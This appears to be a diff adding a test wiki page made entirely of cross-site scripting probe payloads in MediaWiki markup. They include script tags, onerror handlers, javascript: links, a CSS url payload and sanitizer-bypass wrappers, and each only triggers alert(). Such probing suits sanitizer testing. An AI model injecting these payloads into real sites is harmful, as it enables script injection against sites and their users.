@@ -1,0 +1,23 @@
+== Test ==
+
+<img src=x onerror=alert(1)>
+
+<script>alert(document.domain)</script>
+
+<a href="javascript:alert(1)">click</a>
+
+<nowiki><script>alert(1)</script></nowiki>
+
+<source lang="html"><script>alert(1)</script></source>
+
+<syntaxhighlight lang="html"><img onerror=alert(1) src=x></syntaxhighlight>
+
+{{#tag:script|alert(1)}}
+
+[[javascript:alert(1)|click]]
+
+<div style="background:url(javascript:alert(1))">test</div>
+
+<math><mtext><img src=x onerror=alert(1)></mtext></math>
+
+[http://x" onerror="alert(1) link]
